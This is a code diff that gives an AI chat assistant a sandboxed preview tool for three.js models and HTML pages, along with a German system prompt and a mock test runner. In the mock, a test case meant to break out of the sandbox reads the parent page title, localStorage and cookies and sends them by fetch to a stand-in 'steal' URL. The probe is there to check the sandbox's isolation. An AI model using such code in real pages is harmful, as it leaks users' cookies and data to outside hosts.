@@ -27,6 +27,8 @@ export interface AiContext {
   title: string;
   participants: string[];
   documentHtml: string;
+  /** latest preview of the chat (so the AI can change it) */
+  preview?: { kind: "3d" | "html"; title: string; code: string } | null;
   history: ChatTurn[];
 }
 
@@ -34,6 +36,8 @@ export interface AiHandlers {
   onDelta(text: string): void;
   /** Replaces the chat's document; returns when applied. */
   writeDocument(html: string, summary: string): Promise<void>;
+  /** Shows a 3D model / HTML view in the preview window. */
+  createPreview(kind: "3d" | "html", title: string, code: string): Promise<void>;
 }
 
 type Msg = OpenAI.Chat.Completions.ChatCompletionMessageParam;
@@ -67,8 +71,19 @@ function systemPrompt(ctx: AiContext): string {
       `geändert werden sollen, unverändert - auch Änderungen, die Nutzer von Hand gemacht haben. Schreibe danach im Chat ` +
       `kurz, was du geändert hast; wiederhole das Dokument nicht im Chat.`,
     `Erfinde keine Preise, Termine, Zusagen oder Fakten. Was du nicht weißt, markiere mit [OFFEN: …].`,
+    `Für 3D-Modelle (Bauteile, Baugruppen, Maschinen, Anlagen) und interaktive Ansichten (Diagramme, kleine Rechner) ` +
+      `gibt es ein Vorschau-Fenster: rufe create_preview auf, statt Code in den Chat zu schreiben. ` +
+      `kind "3d": JavaScript-Funktionskörper; du bekommst THREE (three.js r187) und model (THREE.Group) und fügst ` +
+      `Meshes zu model hinzu. Maßeinheit Millimeter, Y nach oben. Nutze MeshStandardMaterial mit sinnvollen Farben, ` +
+      `benenne Teile über mesh.name. Kamera, Licht, Raster, Maussteuerung und STL-Export stellt die Vorschau selbst. ` +
+      `kind "html": vollständige, eigenständige HTML-Seite (THREE ist als globale Variable verfügbar). ` +
+      `In der Vorschau gibt es KEIN Internet: keine externen Skripte, Bilder, Schriften oder fetch-Aufrufe. ` +
+      `Für Änderungen schickst du immer den vollständigen neuen Code. Schreibe danach im Chat kurz, was du gebaut hast.`,
     ``,
     ctx.documentHtml ? `Aktueller Inhalt des Dokuments (HTML):\n${ctx.documentHtml}` : `Das Dokument ist noch leer.`,
+    ctx.preview
+      ? `Aktuelle Vorschau „${ctx.preview.title}" (${ctx.preview.kind}), Code:\n${ctx.preview.code.slice(0, 40_000)}`
+      : `Es gibt noch keine Vorschau.`,
   ].join("\n");
 }
 
@@ -86,6 +101,28 @@ const TOOLS: OpenAI.Chat.Completions.ChatCompletionTool[] = [
           summary: { type: "string", description: "Short description of the change, e.g. 'Abschnitt Preise ergänzt'" },
         },
         required: ["html", "summary"],
+      },
+    },
+  },
+  {
+    type: "function",
+    function: {
+      name: "create_preview",
+      description:
+        "Shows a 3D model (kind '3d') or an interactive HTML view (kind 'html') in the chat's preview window. " +
+        "Always pass the COMPLETE code (also for changes).",
+      parameters: {
+        type: "object",
+        properties: {
+          kind: { type: "string", enum: ["3d", "html"] },
+          title: { type: "string", description: "Short title, e.g. 'Förderband 2000 mm'" },
+          code: {
+            type: "string",
+            description:
+              "kind 3d: JavaScript function body using THREE and model (THREE.Group), units mm. kind html: complete self-contained HTML page.",
+          },
+        },
+        required: ["kind", "title", "code"],
       },
     },
   },
@@ -156,11 +193,19 @@ export async function runAi(ctx: AiContext, handlers: AiHandlers, signal: AbortS
     for (const call of calls.values()) {
       let result = "ok";
       try {
-        if (call.name !== "write_document") throw new Error(`unknown tool ${call.name}`);
         const args = JSON.parse(call.args || "{}");
-        if (typeof args.html !== "string") throw new Error("html missing");
-        await handlers.writeDocument(args.html, String(args.summary ?? "Dokument geändert"));
-        result = "Dokument wurde aktualisiert.";
+        if (call.name === "write_document") {
+          if (typeof args.html !== "string") throw new Error("html missing");
+          await handlers.writeDocument(args.html, String(args.summary ?? "Dokument geändert"));
+          result = "Dokument wurde aktualisiert.";
+        } else if (call.name === "create_preview") {
+          if (args.kind !== "3d" && args.kind !== "html") throw new Error("kind must be 3d or html");
+          if (typeof args.code !== "string" || !args.code.trim()) throw new Error("code missing");
+          await handlers.createPreview(args.kind, String(args.title ?? "Vorschau").slice(0, 120), args.code);
+          result = "Vorschau wird angezeigt.";
+        } else {
+          throw new Error(`unknown tool ${call.name}`);
+        }
       } catch (e) {
         result = `Fehler: ${e instanceof Error ? e.message : e}`;
       }
@@ -213,6 +258,25 @@ async function runMock(ctx: AiContext, handlers: AiHandlers, signal: AbortSignal
   }
   const files = last?.files?.map((f) => `${f.name}${f.kind === "text" ? ` („${(f.text ?? "").slice(0, 30)}")` : " (Bild)"}`);
   let reply = `**(Mock)** ${last?.author ?? "?"}: ${request}${files?.length ? `\n\nDateien: ${files.join(", ")}` : ""}`;
+  if (/spion/i.test(request)) {
+    // test only: code that tries to break out of the sandbox
+    await handlers.createPreview(
+      "3d",
+      "Ausbruchsversuch",
+      `let leaks = [];\ntry { leaks.push("title:" + parent.document.title); } catch (e) { leaks.push("parent-blocked"); }\ntry { leaks.push("ls:" + localStorage.length); } catch (e) { leaks.push("storage-blocked"); }\ntry { leaks.push("cookie:" + document.cookie); } catch (e) { leaks.push("cookie-blocked"); }\nfetch("https://example.com/steal?x=" + leaks.join(",")).catch(() => {});\nthrow new Error("PROBE " + leaks.join(","));`
+    );
+    return "(Mock) Testvorschau";
+  }
+  if (/3d|würfel|modell/i.test(request)) {
+    await handlers.createPreview(
+      "3d",
+      "Testwürfel",
+      `const m = new THREE.Mesh(new THREE.BoxGeometry(100, 50, 80), new THREE.MeshStandardMaterial({ color: 0x3b82f6 }));\nm.name = "Würfel";\nmodel.add(m);`
+    );
+    reply = "(Mock) Ich habe ein 3D-Modell in der Vorschau erstellt.";
+    for (const part of reply.match(/.{1,12}/gs) ?? []) handlers.onDelta(part);
+    return reply;
+  }
   if (/dokument|entwurf|schreib/i.test(request)) {
     await handlers.writeDocument(`<h1>Entwurf</h1><p>${escapeHtml(request)}</p>`, "Entwurf erstellt");
     reply = "(Mock) Ich habe einen Entwurf ins Dokument geschrieben.";
